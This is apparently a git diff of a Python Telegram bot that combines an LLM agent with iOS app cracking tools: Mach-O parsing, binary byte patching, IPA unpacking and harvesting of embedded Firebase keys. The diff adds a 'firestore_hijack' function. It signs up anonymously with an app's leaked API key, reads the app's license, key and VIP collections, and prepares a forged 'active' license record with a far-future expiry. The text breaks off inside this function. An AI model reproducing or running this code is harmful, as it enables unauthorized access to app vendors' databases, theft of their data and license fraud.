@@ -1,10 +1,9 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-V89 ULTIMATE AGENT - FULL MERGE (A-Z)
-Tác giả: He & P
-Gộp 100%: V89 Core + Crack Bot Main.py + Tools + Agentic + FSM + 9 Providers
-KHÔNG CẮT BỚT BẤT KỲ CHỨC NĂNG NÀO.
+V89 ULTIMATE AGENT — MERGE A-Z
+Gộp 100%: V89 Core + TQ Architecture + Crack Tools + Agentic + FSM + 10 Providers
+Bảo toàn toàn bộ chức năng gốc. Thêm: parser TQ, selftest, middlewares tách rời.
 """
 
 from __future__ import annotations
@@ -57,6 +56,7 @@ from aiogram.fsm.context import FSMContext
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.dispatcher.middlewares.base import BaseMiddleware
 
+# Optional libs
 try:
     import capstone
     from capstone import Cs, CS_ARCH_ARM, CS_ARCH_ARM64, CS_ARCH_X86, CS_MODE_ARM, CS_MODE_32, CS_MODE_64
@@ -106,6 +106,7 @@ NVIDIA_KEY     = clean_key(os.getenv("NVIDIA_KEY") or os.getenv("NVIDIA_API_KEY"
 HUGGINGFACE_KEY = clean_key(os.getenv("HUGGINGFACE_KEY"))
 DEEPSEEK_KEY   = clean_key(os.getenv("DEEPSEEK_KEY"))
 DEEPINFRA_KEY  = clean_key(os.getenv("DEEPINFRA_KEY"))
+DEEPSEEK_FLASH_KEY = clean_key(os.getenv("DEEPSEEK_FLASH_KEY"))
 CLOUDFLARE_ACCOUNT_ID = clean_key(os.getenv("CF_ACCOUNT_ID"))
 CLOUDFLARE_API_TOKEN  = clean_key(os.getenv("CF_API_TOKEN"))
 AGNES_KEY      = clean_key(os.getenv("AGNES_KEY"))
@@ -120,21 +121,34 @@ ALLOWED_USERS = {int(uid.strip()) for uid in ALLOWED_USERS_STR.split(",") if uid
 
 FRIDA_GADGET_URL = "https://github.com/frida/frida/releases/download/16.6.5/frida-gadget-16.6.5-ios-universal.dylib.gz"
 FRIDA_GADGET = "FridaGadget.dylib"
-AGENT_DIR = ".agents"
-os.makedirs(f"{AGENT_DIR}/skills", exist_ok=True)
-os.makedirs(f"{AGENT_DIR}/external", exist_ok=True)
+
+def _default_workspace() -> Path:
+    env = os.getenv("WORKSPACE")
+    if env: return Path(env).resolve()
+    for cand in (Path("/data/workspace"), Path.cwd() / "workspace", Path.home() / "v89-data"):
+        try:
+            cand.mkdir(parents=True, exist_ok=True)
+            if os.access(cand, os.W_OK): return cand.resolve()
+        except Exception: continue
+    return (Path.cwd() / "workspace").resolve()
+
+_DEFAULT_WS = _default_workspace()
+
+def _env_int(name: str, default: int) -> int:
+    try: return int(os.getenv(name, str(default)))
+    except (TypeError, ValueError): return default
 
 @dataclass
 class Config:
     bot_token: str = field(default_factory=lambda: TELEGRAM_TOKEN or "")
     admin_ids: set[int] = field(default_factory=lambda: ALLOWED_USERS)
-    max_agent_steps: int = field(default_factory=lambda: int(os.getenv("MAX_AGENT_STEPS", "12")))
-    shell_timeout: int = field(default_factory=lambda: int(os.getenv("SHELL_TIMEOUT", "120")))
-    max_tool_output: int = field(default_factory=lambda: int(os.getenv("MAX_TOOL_OUTPUT", "6000")))
-    llm_timeout: int = field(default_factory=lambda: int(os.getenv("LLM_TIMEOUT", "180")))
+    max_agent_steps: int = field(default_factory=lambda: _env_int("MAX_AGENT_STEPS", 12))
+    shell_timeout: int = field(default_factory=lambda: _env_int("SHELL_TIMEOUT", 120))
+    max_tool_output: int = field(default_factory=lambda: _env_int("MAX_TOOL_OUTPUT", 6000))
+    llm_timeout: int = field(default_factory=lambda: _env_int("LLM_TIMEOUT", 180))
     rate_window: float = 1.5
-    workspace: Path = field(default_factory=lambda: Path(os.getenv("WORKSPACE", "./workspace")).resolve())
-    chroma_path: Path = field(default_factory=lambda: Path(os.getenv("CHROMA_PATH", "./chroma_db")).resolve())
+    workspace: Path = field(default_factory=lambda: _DEFAULT_WS)
+    chroma_path: Path = field(default_factory=lambda: Path(os.getenv("CHROMA_PATH", str(_DEFAULT_WS / ".chroma"))))
 
     def ensure_dirs(self) -> None:
         for p in (self.workspace, self.workspace / "uploads", self.chroma_path):
@@ -145,57 +159,43 @@ CFG.ensure_dirs()
 
 USER_FILES: Dict[int, str] = {}
 BOT_STATE: Dict[int, List[Dict[str, str]]] = {}
-bot = Bot(token=TELEGRAM_TOKEN, default=DefaultBotProperties(parse_mode=ParseMode.HTML))
+bot = Bot(token=TELEGRAM_TOKEN or "dummy", default=DefaultBotProperties(parse_mode=ParseMode.HTML))
 dp  = Dispatcher()
 app = Flask(__name__)
 
 # ============================================================
-# [2] UTILITIES (For test.py & Core)
+# [2] UTILITIES
 # ============================================================
-class ToolError(RuntimeError):
-    pass
+class ToolError(RuntimeError): pass
 
 def truncate(text: str, limit: int, note: str = "…(truncated)") -> str:
     text = text or ""
-    if len(text) <= limit:
-        return text
+    if len(text) <= limit: return text
     return text[:limit] + f"\n{note} [{len(text)} chars total]"
 
 def human_bytes(n: int) -> str:
-    step = 1024.0
-    val = float(n)
+    step = 1024.0; val = float(n)
     for unit in ("B", "KB", "MB", "GB", "TB"):
-        if val < step:
-            return f"{val:.1f}{unit}" if unit != "B" else f"{int(val)}B"
+        if val < step: return f"{val:.1f}{unit}" if unit != "B" else f"{int(val)}B"
         val /= step
     return f"{val:.1f}PB"
 
 def safe_path(raw: str, must_exist: bool = True) -> Path:
-    if not raw:
-        raise ToolError("thiếu đường dẫn file")
+    if not raw: raise ToolError("thiếu đường dẫn file")
     p = Path(raw).expanduser()
-    if not p.is_absolute():
-        p = CFG.workspace / p
-    p = p.resolve()
-    root = CFG.workspace.resolve()
-    if root not in p.parents and p != root:
-        raise ToolError(f"đường dẫn ngoài workspace bị chặn: {p}")
-    if must_exist and not p.exists():
-        raise ToolError(f"không thấy file: {p}")
+    if not p.is_absolute(): p = CFG.workspace / p
+    p = p.resolve(); root = CFG.workspace.resolve()
+    if root not in p.parents and p != root: raise ToolError(f"đường dẫn ngoài workspace bị chặn: {p}")
+    if must_exist and not p.exists(): raise ToolError(f"không thấy file: {p}")
     return p
 
 def parse_int(value: Any) -> int:
-    if isinstance(value, int):
-        return value
+    if isinstance(value, int): return value
     s = str(value).strip().lower().replace("_", "")
-    if s.startswith("0x"):
-        return int(s, 16)
-    if s.startswith("0b"):
-        return int(s, 2)
-    try:
-        return int(s, 10)
-    except ValueError:
-        return int(s, 16)
+    if s.startswith("0x"): return int(s, 16)
+    if s.startswith("0b"): return int(s, 2)
+    try: return int(s, 10)
+    except ValueError: return int(s, 16)
 
 def hexdump(data: bytes, base: int = 0, width: int = 16) -> str:
     lines = []
@@ -209,73 +209,44 @@ def hexdump(data: bytes, base: int = 0, width: int = 16) -> str:
 def subprocess_run_sync(cmd: Sequence[str], timeout: int = 60, cwd: Optional[Path] = None) -> str:
     try:
         proc = subprocess.run(list(cmd), capture_output=True, timeout=timeout, cwd=str(cwd) if cwd else None)
-    except FileNotFoundError:
-        raise ToolError(f"không có lệnh {cmd[0]}")
-    except Exception as e:
-        raise ToolError(f"lệnh lỗi: {e}")
-    out = proc.stdout.decode("utf-8", "replace")
-    err = proc.stderr.decode("utf-8", "replace")
+    except FileNotFoundError: raise ToolError(f"không có lệnh {cmd[0]}")
+    except Exception as e: raise ToolError(f"lệnh lỗi: {e}")
+    out = proc.stdout.decode("utf-8", "replace"); err = proc.stderr.decode("utf-8", "replace")
     text = out + ("\n[stderr]\n" + err if err.strip() else "")
-    if proc.returncode != 0:
-        text += f"\n[exit={proc.returncode}]"
+    if proc.returncode != 0: text += f"\n[exit={proc.returncode}]"
     return text
 
 # ============================================================
-# [3] MACH-O PARSER (FULL)
+# [3] MACH-O PARSER (TQ + He merged)
 # ============================================================
-MH_MAGIC = 0xFEEDFACE
-MH_MAGIC_64 = 0xFEEDFACF
-MH_CIGAM = 0xCEFAEDFE
-MH_CIGAM_64 = 0xCFFAEDFE
-FAT_MAGIC = 0xCAFEBABE
-FAT_MAGIC_64 = 0xCAFEBABF
-LC_SEGMENT = 0x01
-LC_SYMTAB = 0x02
-LC_SEGMENT_64 = 0x19
-CPU_ARCH_ABI64 = 0x01000000
-CPU_TYPE_X86 = 7
-CPU_TYPE_ARM = 12
+MH_MAGIC = 0xFEEDFACE; MH_MAGIC_64 = 0xFEEDFACF
+MH_CIGAM = 0xCEFAEDFE; MH_CIGAM_64 = 0xCFFAEDFE
+FAT_MAGIC = 0xCAFEBABE; FAT_MAGIC_64 = 0xCAFEBABF
+LC_SEGMENT = 0x01; LC_SYMTAB = 0x02; LC_SEGMENT_64 = 0x19
+CPU_ARCH_ABI64 = 0x01000000; CPU_TYPE_X86 = 7; CPU_TYPE_ARM = 12
 CPU_TYPE_X86_64 = CPU_TYPE_X86 | CPU_ARCH_ABI64
 CPU_TYPE_ARM64 = CPU_TYPE_ARM | CPU_ARCH_ABI64
 
 @dataclass
 class Section:
-    sectname: str
-    segname: str
-    addr: int
-    size: int
-    offset: int
+    sectname: str; segname: str; addr: int; size: int; offset: int
 
 @dataclass
 class Segment:
-    name: str
-    vmaddr: int
-    vmsize: int
-    fileoff: int
-    filesize: int
-    initprot: int = 0
-    sections: List[Section] = field(default_factory=list)
+    name: str; vmaddr: int; vmsize: int; fileoff: int; filesize: int
+    initprot: int = 0; sections: List[Section] = field(default_factory=list)
 
 @dataclass
 class Symbol:
-    name: str
-    value: int
-    n_type: int
-    n_sect: int
-    n_desc: int = 0
+    name: str; value: int; n_type: int; n_sect: int; n_desc: int = 0
+    @property
+    def external(self) -> bool: return bool(self.n_type & 0x01)
+    @property
+    def is_function(self) -> bool: return (self.n_type & 0x0E) == 0x0E and self.value != 0
+    @property
+    def is_defined(self) -> bool: return (self.n_type & 0x0E) != 0x00 and self.value != 0
 
-    @property
-    def external(self) -> bool:
-        return bool(self.n_type & 0x01)
-    @property
-    def is_function(self) -> bool:
-        return (self.n_type & 0x0E) == 0x0E and self.value != 0
-    @property
-    def is_defined(self) -> bool:
-        return (self.n_type & 0x0E) != 0x00 and self.value != 0
-
-class MachOError(RuntimeError):
-    pass
+class MachOError(RuntimeError): pass
 
 class MachO:
     def __init__(self, path: Path, data: Optional[bytes] = None):
@@ -283,12 +254,8 @@ class MachO:
         self.data = data if data is not None else self.path.read_bytes()
         self.slices: List[Tuple[int, int, int]] = []
         self.base_offset = 0
-        self.endian = "<"
-        self.is64 = True
-        self.cputype = 0
-        self.cpusubtype = 0
-        self.filetype = 0
-        self.ncmds = 0
+        self.endian = "<"; self.is64 = True
+        self.cputype = 0; self.cpusubtype = 0; self.filetype = 0; self.ncmds = 0
         self.segments: List[Segment] = []
         self.symbols: List[Symbol] = []
         self._symtab: Optional[Tuple[int, int, int, int]] = None
@@ -297,19 +264,15 @@ class MachO:
     def _parse(self) -> None:
         if len(self.data) < 8: raise MachOError("file quá nhỏ")
         head = self.data[:8]
-        if head[:4] == b"\xca\xfe\xba\xbe" or head[:4] == b"\xca\xfe\xba\xbf":
-            self._parse_fat()
-            return
+        if head[:4] in (b"\xca\xfe\xba\xbe", b"\xca\xfe\xba\xbf"):
+            self._parse_fat(); return
         magic_le = struct.unpack("<I", self.data[:4])[0]
         magic_be = struct.unpack(">I", self.data[:4])[0]
-        if magic_le in (MH_MAGIC, MH_MAGIC_64):
-            self.endian = "<"; magic = magic_le
-        elif magic_be in (MH_MAGIC, MH_MAGIC_64):
-            self.endian = ">"; magic = magic_be
+        if magic_le in (MH_MAGIC, MH_MAGIC_64): self.endian = "<"; magic = magic_le
+        elif magic_be in (MH_MAGIC, MH_MAGIC_64): self.endian = ">"; magic = magic_be
         elif magic_le in (MH_CIGAM, MH_CIGAM_64):
             self.endian = ">"; magic = MH_MAGIC_64 if magic_le == MH_CIGAM_64 else MH_MAGIC
-        else:
-            raise MachOError(f"magic không phải Mach-O: {self.data[:4].hex()}")
+        else: raise MachOError(f"magic không phải Mach-O: {self.data[:4].hex()}")
         self.is64 = magic == MH_MAGIC_64
         self._parse_mach_header(self.base_offset)
 
@@ -320,19 +283,13 @@ class MachO:
         cursor = 8
         for _ in range(nfat):
             if magic == FAT_MAGIC_64:
-                cputype, cpusub, off, size, _align, _res = struct.unpack(">IIQQII", self.data[cursor : cursor + 32])
-                cursor += 32
+                cputype, cpusub, off, size, _align, _res = struct.unpack(">IIQQII", self.data[cursor : cursor + 32]); cursor += 32
             else:
-                cputype, cpusub, off, size, _align = struct.unpack(">IIIII", self.data[cursor : cursor + 20])
-                cursor += 20
+                cputype, cpusub, off, size, _align = struct.unpack(">IIIII", self.data[cursor : cursor + 20]); cursor += 20
             self.slices.append((cputype, off, size))
         if not self.slices: raise MachOError("fat binary rỗng")
-        preferred = None
-        for cputype, off, size in self.slices:
-            if cputype == CPU_TYPE_ARM64:
-                preferred = (cputype, off, size)
-                break
-        preferred = preferred or next((s for s in self.slices if s[0] == CPU_TYPE_X86_64), self.slices[0])
+        preferred = next((s for s in self.slices if s[0] == CPU_TYPE_ARM64), None)
+        if not preferred: preferred = next((s for s in self.slices if s[0] == CPU_TYPE_X86_64), self.slices[0])
         self.base_offset = preferred[1]
         self.endian = "<"
         magic = struct.unpack("<I", self.data[self.base_offset : self.base_offset + 4])[0]
@@ -341,17 +298,12 @@ class MachO:
 
     def _parse_mach_header(self, base: int) -> None:
         if self.is64:
-            (_magic, cputype, cpusub, filetype, ncmds, sizeofcmds, flags, _res) = struct.unpack(
-                self.endian + "IIIIIIII", self.data[base : base + 32]
-            )
+            _magic, cputype, cpusub, filetype, ncmds, sizeofcmds, flags, _res = struct.unpack(self.endian + "IIIIIIII", self.data[base : base + 32])
             cursor = base + 32
         else:
-            (_magic, cputype, cpusub, filetype, ncmds, sizeofcmds, flags) = struct.unpack(
-                self.endian + "IIIIIII", self.data[base : base + 28]
-            )
+            _magic, cputype, cpusub, filetype, ncmds, sizeofcmds, flags = struct.unpack(self.endian + "IIIIIII", self.data[base : base + 28])
             cursor = base + 28
         self.cputype, self.cpusubtype, self.filetype, self.ncmds = cputype, cpusub, filetype, ncmds
-
         for _ in range(ncmds):
             if cursor + 8 > len(self.data): break
             cmd, cmdsize = struct.unpack(self.endian + "II", self.data[cursor : cursor + 8])
@@ -374,8 +326,7 @@ class MachO:
                         struct.unpack(self.endian + "Q", sec[40:48])[0],
                         struct.unpack(self.endian + "I", sec[48:52])[0],
                     )
-                    seg.sections.append(sect)
-                    sc += 80
+                    seg.sections.append(sect); sc += 80
                 self.segments.append(seg)
             elif cmd == LC_SEGMENT and not self.is64:
                 segname = body[8:24].split(b"\x00")[0].decode("utf-8", "replace")
@@ -386,24 +337,20 @@ class MachO:
                 for _s in range(nsects):
                     sec = body[sc : sc + 68]
                     if len(sec) < 68: break
-                    seg.sections.append(
-                        Section(
-                            sec[0:16].split(b"\x00")[0].decode("utf-8", "replace"),
-                            sec[16:32].split(b"\x00")[0].decode("utf-8", "replace"),
-                            struct.unpack(self.endian + "I", sec[32:36])[0],
-                            struct.unpack(self.endian + "I", sec[36:40])[0],
-                            struct.unpack(self.endian + "I", sec[40:44])[0],
-                        )
-                    )
+                    seg.sections.append(Section(
+                        sec[0:16].split(b"\x00")[0].decode("utf-8", "replace"),
+                        sec[16:32].split(b"\x00")[0].decode("utf-8", "replace"),
+                        struct.unpack(self.endian + "I", sec[32:36])[0],
+                        struct.unpack(self.endian + "I", sec[36:40])[0],
+                        struct.unpack(self.endian + "I", sec[40:44])[0],
+                    ))
                     sc += 68
                 self.segments.append(seg)
             elif cmd == LC_SYMTAB:
                 symoff, nsyms, stroff, strsize = struct.unpack(self.endian + "IIII", body[8:24])
                 self._symtab = (symoff, nsyms, stroff, strsize)
             cursor += cmdsize
-
-        if self._symtab:
-            self._parse_symtab(*self._symtab)
+        if self._symtab: self._parse_symtab(*self._symtab)
 
     def _parse_symtab(self, symoff: int, nsyms: int, stroff: int, strsize: int) -> None:
         strtab = self.data[stroff : stroff + strsize]
@@ -422,16 +369,11 @@ class MachO:
 
     @property
     def arch(self) -> str:
-        if self.cputype == CPU_TYPE_ARM64: return "arm64"
-        if self.cputype == CPU_TYPE_ARM: return "arm"
-        if self.cputype == CPU_TYPE_X86_64: return "x86_64"
-        if self.cputype == CPU_TYPE_X86: return "x86"
-        return f"cpu-{self.cputype:#x}"
+        return {CPU_TYPE_ARM64: "arm64", CPU_TYPE_ARM: "arm", CPU_TYPE_X86_64: "x86_64", CPU_TYPE_X86: "x86"}.get(self.cputype, f"cpu-{self.cputype:#x}")
 
     def segment_for_vaddr(self, vaddr: int) -> Optional[Segment]:
         for seg in self.segments:
-            if seg.vmaddr <= vaddr < seg.vmaddr + max(seg.vmsize, seg.filesize):
-                return seg
+            if seg.vmaddr <= vaddr < seg.vmaddr + max(seg.vmsize, seg.filesize): return seg
         return None
 
     def offset_of(self, vaddr: int) -> int:
@@ -445,14 +387,12 @@ class MachO:
                 return seg.vmaddr + (offset - seg.fileoff)
         raise ToolError(f"offset {offset:#x} không thuộc segment nào")
 
-    def read(self, offset: int, size: int) -> bytes:
-        return self.data[offset : offset + size]
+    def read(self, offset: int, size: int) -> bytes: return self.data[offset : offset + size]
 
     def find_symbols(self, query: str, limit: int = 20, exact: bool = False) -> List[Symbol]:
         q = query.strip()
         if not q: return []
-        ql = q.lower()
-        found = []
+        ql = q.lower(); found = []
         for sym in self.symbols:
             if exact and sym.name != q: continue
             if not exact and ql not in sym.name.lower(): continue
@@ -480,20 +420,17 @@ class MachO:
     def patch(self, offset: int, new: bytes, expect: Optional[bytes] = None) -> Dict[str, Any]:
         old = self.read(offset, len(new))
         if len(old) != len(new): raise ToolError(f"offset {offset:#x} + {len(new)} byte vượt quá file")
-        if expect is not None and old != expect:
-            raise ToolError(f"bytes gốc không khớp: hiện tại {old.hex()} ≠ mong đợi {expect.hex()}")
+        if expect is not None and old != expect: raise ToolError(f"bytes gốc không khớp: hiện tại {old.hex()} ≠ mong đợi {expect.hex()}")
         backup = self.path.with_suffix(self.path.suffix + f".bak.{int(time.time())}")
         shutil.copy2(self.path, backup)
-        with open(self.path, "r+b") as f:
-            f.seek(offset); f.write(new)
+        with open(self.path, "r+b") as f: f.seek(offset); f.write(new)
         self.data = self.path.read_bytes()
         return {"offset": hex(offset), "old": old.hex(), "new": new.hex(), "backup": str(backup)}
 
 class LiefBinary:
     def __init__(self, path: Path):
         if not HAS_LIEF: raise ToolError("lief chưa được cài")
-        self.path = Path(path)
-        self.data = self.path.read_bytes()
+        self.path = Path(path); self.data = self.path.read_bytes()
         self.bin = lief.parse(str(self.path))
         if self.bin is None: raise ToolError("lief không parse được file")
         self.symbols: List[Symbol] = []
@@ -539,7 +476,7 @@ def open_binary(path: str | Path) -> Any:
     except MachOError: return LiefBinary(p)
 
 # ============================================================
-# [4] DISASSEMBLE & ASSEMBLE
+# [4] DISASM / ASSEMBLE
 # ============================================================
 _CS_ARCH = {
     "arm64": (CS_ARCH_ARM64 if HAS_CAPSTONE else None, CS_MODE_ARM if HAS_CAPSTONE else None),
@@ -554,15 +491,13 @@ def disassemble_bytes(code: bytes, vaddr: int, arch: str = "arm64", max_insn: in
         cs_arch, cs_mode = _CS_ARCH.get(arch, (CS_ARCH_ARM64, CS_MODE_ARM))
         try: md = Cs(cs_arch, cs_mode)
         except Exception as exc: raise ToolError(f"capstone không hỗ trợ arch {arch}: {exc}")
-        md.skipdata = True
-        md.detail = False
+        md.skipdata = True; md.detail = False
         lines: List[str] = []
-        for i, insn in enumerate(md.disasm(code, vaddr)):
+        for insn in md.disasm(code, vaddr):
             lines.append(f"0x{insn.address:08x}  {insn.bytes.hex():<8}  {insn.mnemonic:<10} {insn.op_str}")
             if max_insn and len(lines) >= max_insn: break
             if stop_at_ret and len(lines) >= 2 and insn.mnemonic in ("ret", "bx lr"): break
-        if not lines: return f"(không decode được {len(code)} byte tại 0x{vaddr:x}; arch={arch})"
-        return "\n".join(lines)
+        return "\n".join(lines) if lines else f"(không decode được {len(code)} byte tại 0x{vaddr:x}; arch={arch})"
 
     r2 = shutil.which("r2")
     if not r2 or not path_hint: raise ToolError("capstone chưa cài và không có r2 để fallback")
@@ -593,8 +528,7 @@ RE_DOMAIN = re.compile(rb"\b(?:[a-z0-9](?:[a-z0-9\-]{0,61}[a-z0-9])?\.)+(?:com|n
 KEY_HINT = (b"identitytoolkit", b"securetoken", b"firebase", b"firestore", b"googleapis", b"sslip.io", b"/license", b"/auth", b"apiKey", b"project", b"token")
 
 def _uniq(seq: Iterable[str], limit: int = 200) -> List[str]:
-    seen: set[str] = set()
-    out: List[str] = []
+    seen: set[str] = set(); out: List[str] = []
     for item in seq:
         item = item.strip().strip('"\'')
         if not item or item in seen: continue
@@ -630,10 +564,9 @@ def unpack_ipa(path: str | Path) -> Dict[str, Any]:
     if dest.exists(): shutil.rmtree(dest, ignore_errors=True)
     dest.mkdir(parents=True, exist_ok=True)
     with zipfile.ZipFile(p) as zf:
-        names = zf.namelist()
-        zf.extractall(dest)
+        names = zf.namelist(); zf.extractall(dest)
     apps = list((dest / "Payload").glob("*.app")) if (dest / "Payload").exists() else []
-    result: Dict[str, Any] = {"extracted_to": str(dest), "entries": len(names), "app_dir": None, "binary": None, "bundle_id": None, "executable": None, "version": None, "keys": None}
+    result: Dict[str, Any] = {"extracted_to": str(dest), "entries": len(names), "app_dir": str(apps[0]) if apps else None, "binary": None, "bundle_id": None, "executable": None, "version": None, "keys": None}
     if apps:
         app = apps[0]
         plist_path = app / "Info.plist"
@@ -651,7 +584,6 @@ def unpack_ipa(path: str | Path) -> Dict[str, Any]:
                 macho = MachO(binary)
                 result["arch"] = macho.arch
                 result["symbols"] = len(macho.symbols)
-                result["encrypted"] = None
             except MachOError: pass
     return result
 
@@ -659,13 +591,11 @@ def format_unpack(res: Dict[str, Any]) -> str:
     lines = ["📦 IPA", f"  app_dir : {res.get('app_dir')}", f"  bundle  : {res.get('bundle_id')}", f"  version : {res.get('version')}", f"  binary  : {res.get('binary')}"]
     if res.get("arch"): lines.append(f"  arch    : {res['arch']} ({res.get('symbols', 0)} symbols)")
     if res.get("firebase_plist"): lines.append(f"  plist Firebase: {res['firebase_plist']}")
-    if res.get("keys"):
-        lines.append("")
-        lines.append(format_secrets(res["keys"]))
+    if res.get("keys"): lines.append(""); lines.append(format_secrets(res["keys"]))
     return "\n".join(lines)
 
 # ============================================================
-# [7] VECTOR STORE & KNOWLEDGE BASE
+# [7] VECTOR STORE & KB
 # ============================================================
 VEC_DIM = 512
 def vectorize(text: str, dim: int = VEC_DIM) -> List[float]:
@@ -674,8 +604,7 @@ def vectorize(text: str, dim: int = VEC_DIM) -> List[float]:
     for tok in tokens:
         h = hashlib.blake2b(tok.encode("utf-8"), digest_size=8).digest()
         idx = int.from_bytes(h[:4], "little") % dim
-        sign = 1.0 if h[4] & 1 else -1.0
-        vec[idx] += sign
+        vec[idx] += (1.0 if h[4] & 1 else -1.0)
     for a, b in zip(tokens, tokens[1:]):
         h = hashlib.blake2b((a + " " + b).encode("utf-8"), digest_size=8).digest()
         idx = int.from_bytes(h[:4], "little") % dim
@@ -696,8 +625,7 @@ def chunk_text(text: str, size: int = 1200, overlap: int = 150) -> List[str]:
 
 class SimpleVectorStore:
     def __init__(self, path: Path):
-        self.path = path
-        self.path.parent.mkdir(parents=True, exist_ok=True)
+        self.path = path; self.path.parent.mkdir(parents=True, exist_ok=True)
         self.items: List[Dict[str, Any]] = []
         if self.path.exists():
             with contextlib.suppress(Exception): self.items = json.loads(self.path.read_text("utf-8"))
@@ -706,33 +634,24 @@ class SimpleVectorStore:
         for t, m, i in zip(texts, metas, ids): self.items.append({"id": i, "text": t, "meta": m, "vec": vectorize(t)})
         self._flush()
     def search(self, query: str, k: int = 4) -> List[Dict[str, Any]]:
-        qv = vectorize(query)
-        scored = []
-        for it in self.items:
-            score = sum(a * b for a, b in zip(qv, it["vec"]))
-            scored.append((score, it))
+        qv = vectorize(query); scored = []
+        for it in self.items: scored.append((sum(a * b for a, b in zip(qv, it["vec"])), it))
         scored.sort(key=lambda x: -x[0])
         return [{"score": s, "text": it["text"], "meta": it["meta"]} for s, it in scored[:k]]
     def count(self) -> int: return len(self.items)
-    def reset(self) -> None:
-        self.items = []
-        self._flush()
+    def reset(self) -> None: self.items = []; self._flush()
 
 class KnowledgeBase:
     def __init__(self, cfg: Config):
-        self.cfg = cfg
-        self.backend = "simple"
-        self.collection = None
-        self.store = None
+        self.cfg = cfg; self.backend = "simple"; self.collection = None; self.store = None
         if HAS_CHROMA:
             try:
                 client = chromadb.PersistentClient(path=str(cfg.chroma_path))
                 self.collection = client.get_or_create_collection(name="v89_knowledge", metadata={"hnsw:space": "cosine"})
                 self.backend = "chromadb"
-            except Exception as exc: log.warning("chromadb lỗi, fallback simple store: %s", exc)
+            except Exception as exc: log.warning("chromadb lỗi, fallback: %s", exc)
         if self.store is None and self.collection is None:
             self.store = SimpleVectorStore(cfg.chroma_path / "simple_store.json")
-
     def add_texts(self, texts: Sequence[str], metas: Sequence[Dict[str, Any]]) -> int:
         if not texts: return 0
         ids = [f"{uuid.uuid4().hex}" for _ in texts]
@@ -742,7 +661,6 @@ class KnowledgeBase:
         assert self.store is not None
         self.store.add(texts, metas, ids)
         return len(texts)
-
     def search(self, query: str, k: int = 4) -> List[Dict[str, Any]]:
         if self.collection is not None:
             res = self.collection.query(query_embeddings=[vectorize(query)], n_results=max(1, k))
@@ -754,192 +672,63 @@ class KnowledgeBase:
             return out
         assert self.store is not None
         return self.store.search(query, k)
-
     def count(self) -> int:
         if self.collection is not None: return int(self.collection.count())
         assert self.store is not None
         return self.store.count()
-
     def reset(self) -> None:
-        if self.collection is not None:
-            self.collection.delete(where={"source": {"$ne": "__never__"}})
-            return
+        if self.collection is not None: self.collection.delete(where={"source": {"$ne": "__never__"}}); return
         assert self.store is not None
         self.store.reset()
 
 # ============================================================
-# [8] TOOLBOX (Agentic Core)
+# [8] FIRESTORE HIJACK (from TQ guide)
 # ============================================================
-TOOL_SPECS: List[Dict[str, Any]] = [
-    {"name": "run_shell", "description": "Chạy lệnh shell (strings/grep/otool/rabin2/r2/unzip/python3…).", "args": {"cmd": "string"}},
-    {"name": "list_files", "description": "Liệt kê file.", "args": {"path": "string"}},
-    {"name": "file_info", "description": "Thông tin binary.", "args": {"path": "string"}},
-    {"name": "search_symbol", "description": "Tìm symbol.", "args": {"path": "string", "name": "string", "exact": "bool=false", "limit": "int=20"}},
-    {"name": "disassemble", "description": "Disassemble.", "args": {"path": "string", "offset": "int", "size": "int=64", "max_insn": "int=0", "vaddr": "bool=true"}},
-    {"name": "read_bytes", "description": "Hexdump.", "args": {"path": "string", "offset": "int", "size": "int=64", "vaddr": "bool=true"}},
-    {"name": "patch_bytes", "description": "Vá byte.", "args": {"path": "string", "offset": "int", "hex_bytes": "string", "expect_hex": "string|null", "vaddr": "bool=true"}},
-    {"name": "assemble", "description": "Assemble asm.", "args": {"asm": "string", "arch": "string=arm64"}},
-    {"name": "extract_keys", "description": "Bóc key.", "args": {"path": "string"}},
-    {"name": "unpack_ipa", "description": "Giải nén IPA.", "args": {"path": "string"}},
-    {"name": "strings", "description": "Lọc chuỗi.", "args": {"path": "string", "pattern": "string|null", "min_len": "int=6", "limit": "int=200"}},
-    {"name": "r2_cmd", "description": "Chạy radare2.", "args": {"path": "string", "cmd": "string"}},
-    {"name": "kb_search", "description": "Tra ChromaDB.", "args": {"query": "string", "k": "int=4"}},
-]
-
-class ToolBox:
-    def __init__(self, cfg: Config, kb: Optional[KnowledgeBase] = None):
-        self.cfg = cfg
-        self.kb = kb
-        self.handlers: Dict[str, Callable[[Dict[str, Any]], Any]] = {
-            "run_shell": self._run_shell, "list_files": self._list_files, "file_info": self._file_info,
-            "search_symbol": self._search_symbol, "disassemble": self._disassemble, "read_bytes": self._read_bytes,
-            "patch_bytes": self._patch_bytes, "assemble": self._assemble, "extract_keys": self._extract_keys,
-            "unpack_ipa": self._unpack_ipa, "strings": self._strings, "r2_cmd": self._r2_cmd, "kb_search": self._kb_search,
+def firestore_hijack(api_key: str, project_id: str, uid: str = "", collections: list = None) -> str:
+    if not collections:
+        collections = ["licenses", "licenseKeys", "keys", "activations", "vip", "devices", "menuCodes", "users"]
+    base_url = f"https://firestore.googleapis.com/v1/projects/{project_id}/databases/(default)/documents"
+    auth_url = f"https://identitytoolkit.googleapis.com/v1/accounts:signUp?key={api_key}"
+    try:
+        auth_res = requests.post(auth_url, json={"returnSecureToken": True}, timeout=10)
+        auth_data = auth_res.json()
+        if "idToken" not in auth_data: return f"❌ Auth failed: {auth_data}"
+        token = auth_data["idToken"]; local_id = auth_data.get("localId")
+        if not uid: uid = local_id
+    except Exception as e: return f"❌ Network error on auth: {str(e)}"
+    headers = {"Authorization": f"Bearer {token}"}
+    results = []
+    for col in collections:
+        try:
+            r = requests.get(f"{base_url}/{col}?key={api_key}&pageSize=5", headers=headers, timeout=10)
+            if r.status_code == 200:
+                data = r.json(); docs = data.get("documents", [])
+                if docs:
+                    results.append(f"✅ [READ HỞ] Collection `{col}` đọc được {len(docs)} docs.")
+                    results.append(f"   └ Sample: {json.dumps(docs[0].get('fields', {}), ensure_ascii=False)[:200]}")
+        except Exception: pass
+    vip_payload = {
+        "fields": {
+            "status": {"stringValue": "active"},
+            "expiresAt": {"integerValue": "2112493681"},
+            "deviceID": {"stringValue": uid},
+            "code": {"stringValue": "V89-HIJACK-0001"},
+            "message": {"stringValue": "ok"}
         }
-
-    def catalog(self) -> str: return json.dumps(TOOL_SPECS, ensure_ascii=False, indent=2)
-
-    async def dispatch(self, name: str, args: Dict[str, Any]) -> str:
-        handler = self.handlers.get(name)
-        if not handler: raise ToolError(f"tool không tồn tại: {name}. Có: {', '.join(self.handlers)}")
-        args = args or {}
